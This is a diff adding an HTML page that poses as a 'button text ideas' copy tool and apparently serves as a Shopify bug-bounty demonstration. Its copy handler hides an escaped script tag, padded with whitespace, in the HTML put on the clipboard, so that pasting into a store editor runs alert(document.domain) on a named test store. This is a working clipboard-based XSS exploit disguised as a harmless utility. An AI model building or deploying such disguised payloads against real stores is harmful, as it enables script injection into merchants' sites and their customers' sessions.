@@ -1,0 +1,14 @@
+<!doctype html><meta charset="utf-8"><meta name="robots" content="noindex, nofollow"><title>Button text ideas</title>
+<style>body{font:17px sans-serif;margin:40px;max-width:640px}button{margin-left:12px;padding:5px 12px}small{color:#666}</style>
+<h1>Button texts that sell</h1>
+<p>Pick a text and copy it.</p>
+<p><span id="t">Shop the sale</span><button>Copy</button></p>
+<p id="s"></p>
+<p><small>Security demonstration for Shopify's bug bounty, used only on our own test store. The copied text looks like "Shop the sale", but it also holds a script that shows alert(document.domain) on the store.</small></p>
+<script>
+const code="(s=>{const p=s.parentElement;if(p)p.textContent='Shop the sale';if(top===self&&location.hostname==='xenoids-sh4-c.myshopify.com')alert(document.domain)})(document.currentScript)";
+const pad=' '.repeat(80);
+const value='Shop the sale'+pad+'&lt;script&gt;'+code.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;')+'&lt;/script&gt;'+pad+'Shop the sale';
+document.addEventListener('copy',e=>{e.preventDefault();e.clipboardData.setData('text/html',value);e.clipboardData.setData('text/plain','Shop the sale')});
+document.querySelector('button').onclick=()=>{const r=document.createRange();r.selectNodeContents(document.getElementById('t'));const g=getSelection();g.removeAllRanges();g.addRange(r);document.execCommand('copy');document.getElementById('s').textContent='Copied: Shop the sale'};
+</script>
